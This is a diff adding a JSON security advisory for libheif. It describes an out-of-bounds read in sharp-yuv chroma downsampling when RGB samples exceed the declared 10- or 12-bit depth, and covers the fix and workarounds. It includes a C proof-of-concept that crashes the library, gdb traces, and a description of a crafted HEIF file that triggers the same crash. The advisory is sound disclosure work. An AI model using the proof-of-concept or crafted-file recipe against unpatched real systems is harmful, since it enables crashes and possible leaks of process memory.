@@ -1,0 +1,63 @@
+{
+  "modified": "2026-10-05T16:39:14Z",
+  "published": "2026-10-05T16:39:14Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-q7mw-2fmm-5q94",
+  "details": "### Summary\r\n\r\nWhen libheif converts an RGB image with 10 or 12 bits per component to YCbCr 4:2:0 using the sharp-yuv chroma downsampling, it passes the samples to libsharpyuv without checking that they are within the declared bit depth. libsharpyuv uses each sample as an index into a gamma table that is sized for that bit depth. A sample above the range causes a read outside of the table, and the value found there is used as the index of a second table lookup. The result is a crash or the use of unrelated process memory in the computation of the output pixels.\r\n\r\n\r\n\r\n### Details\r\n\r\nSamples of 9 to 16 bit planes are stored in 16-bit words, so a plane that is declared as 10 or 12 bit can hold larger values. `Op_Any_RGB_to_YCbCr_420_Sharp::convert_colorspace()` (`libheif/color-conversion/rgb2yuv_sharp.cc`) called `SharpYuvConvert()` with the plane and its declared bit depth without validating the sample values. Images with 8 or 16 bits per component are not affected.\r\n\r\nOut-of-range samples can reach the operator in these ways:\r\n\r\n* A crafted file. Some decoders hand through sample values that exceed the declared bit depth: the `unci` decoder for mixed interleave (chroma samples are read at the storage width), and the OpenJPEG decoder plugin for JPEG 2000 codestreams with signed components. If the file signals `matrix_coefficients = 0` with full range, these samples are copied to the R, G and B planes without clipping. Decoding such an image to YCbCr 4:2:0 then runs the sharp-yuv operator. This happens with the default decoding options, for example in `heif-dec input.heif output.jpg`.\r\n* An application that passes an image to the encoder whose planes contain values above the bit depth given to `heif_image_add_plane()`.\r\n\r\nOnly builds with libsharpyuv support are affected (`WITH_LIBSHARPYUV`, enabled by default when the library is found).\r\n\r\n\r\n\r\n### Proof of concept\r\n\r\n**Through the API.** The following program declares 10-bit planes, fills them with larger values and encodes the image with sharp-yuv chroma downsampling:\r\n\r\n    #include \u003clibheif/heif.h\u003e\r\n    #include \u003cstdint.h\u003e\r\n    #include \u003cstdio.h\u003e\r\n\r\n    int main(void)\r\n    {\r\n      const int W = 64, H = 64;\r\n      const enum heif_channel channels[3] = {heif_channel_R, heif_channel_G, heif_channel_B};\r\n\r\n      struct heif_image* img = NULL;\r\n      heif_image_create(W, H, heif_colorspace_RGB, heif_chroma_444, \u0026img);\r\n\r\n      for (int c = 0; c \u003c 3; c++) {\r\n        heif_image_add_plane(img, channels[c], W, H, 10);       /* declared as 10 bit */\r\n\r\n        int stride;\r\n        uint8_t* p = heif_image_get_plane(img, channels[c], \u0026stride);\r\n        for (int y = 0; y \u003c H; y++) {\r\n          uint16_t* row = (uint16_t*) (p + y * stride);\r\n          for (int x = 0; x \u003c W; x++) {\r\n            row[x] = 0x5a5a;                                    /* but filled with values above 1023 */\r\n          }\r\n        }\r\n      }\r\n\r\n      struct heif_context* ctx = heif_context_alloc();\r\n      struct heif_encoder* enc = NULL;\r\n      heif_context_get_encoder_for_format(ctx, heif_compression_AV1, \u0026enc);   /* or heif_compression_HEVC */\r\n\r\n      struct heif_encoding_options* opts = heif_encoding_options_alloc();\r\n      opts-\u003ecolor_conversion_options.preferred_chroma_downsampling_algorithm = heif_chroma_downsampling_sharp_yuv;\r\n      opts-\u003ecolor_conversion_options.only_use_preferred_chroma_algorithm = 1;\r\n\r\n      struct heif_error err = heif_context_encode_image(ctx, img, enc, opts, NULL);\r\n      printf(\"%s\\n\", err.message);\r\n      return 0;\r\n    }\r\n\r\nOn an affected version this crashes inside libsharpyuv:\r\n\r\n    Program received signal SIGSEGV, Segmentation fault.\r\n    #0  SharpYuvLinearToGamma ()\r\n    #1  SharpYuvConvertWithOptions ()\r\n    #2  SharpYuvConvert ()\r\n    #3  Op_Any_RGB_to_YCbCr_420_Sharp::convert_colorspace (...) at libheif/color-conversion/rgb2yuv_sharp.cc\r\n\r\nWith sample values within the 10-bit range the same program encodes successfully.\r\n\r\n**Through a crafted file.** A 14 KB file is sufficient: a 64x64 `unci` image with YCbCr 4:2:2 sampling, mixed interleave, 12-bit Y, Cb and Cr components, a `colr` box of type `nclx` with `matrix_coefficients = 0` and `full_range_flag = 1`, and sample data in which the 16-bit chroma words are larger than 4095. Converting it with the default options crashes in the same function:\r\n\r\n    heif-dec poc.heif out.jpg\r\n\r\n    Program received signal SIGSEGV, Segmentation fault.\r\n    #0  SharpYuvGammaToLinear ()\r\n    #1  SharpYuvConvertWithOptions ()\r\n    #2  SharpYuvConvert ()\r\n    #3  Op_Any_RGB_to_YCbCr_420_Sharp::convert_colorspace (...)\r\n\r\nThe same happens for output to Y4M, and in every application that decodes the image to YCbCr 4:2:0.\r\n\r\n### Impact\r\n\r\nOut-of-bounds read (CWE-125) at an offset that is controlled by the sample value. Typically this crashes the process (denial of service). If the read stays within mapped memory, the content of that memory influences the output pixel values, so a limited disclosure of process memory through the converted image cannot be excluded. No memory is written.\r\n\r\n### Patches\r\nThe sharp-yuv operator now checks the sample range of its input and returns an error (`heif_error_Invalid_input`) instead of calling libsharpyuv.\r\n\r\nIn addition, images that are passed to an encoder are checked for sample values above their bit depth and rejected with `heif_error_Usage_error`, independent of the encoder and of the color conversion that is used. The documentation of `heif_image_add_plane()` now states the value range requirement.\r\n\r\nFixed in commit `8dc32399dea3e6e9e6b4a3acf270feb80008649c`.\r\n\r\n### Workarounds\r\n* Build libheif with `-DWITH_LIBSHARPYUV=OFF`, or\r\n* set `color_conversion_options.preferred_chroma_downsampling_algorithm = heif_chroma_downsampling_average` together with `only_use_preferred_chroma_algorithm = 1` in the decoding and encoding options. This keeps the sharp-yuv operator out of the conversion pipeline. Note that `only_use_preferred_chroma_algorithm` also applies to the upsampling algorithm, so `preferred_chroma_upsampling_algorithm` has to be set to the desired algorithm as well.\r\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "imagemagick",
+        "purl": "pkg:dhi/imagemagick"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.16.0"
+            },
+            {
+              "fixed": "1.23.6"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": ""
+      }
+    },
+    {
+      "package": {
+        "ecosystem": "dhi",
+        "name": "libheif",
+        "purl": "pkg:dhi/libheif"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "1.16.0"
+            },
+            {
+              "fixed": "1.23.6"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "",
+        "source_package": ""
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/strukturag/libheif/security/advisories/GHSA-q7mw-2fmm-5q94"
+    }
+  ]
+}
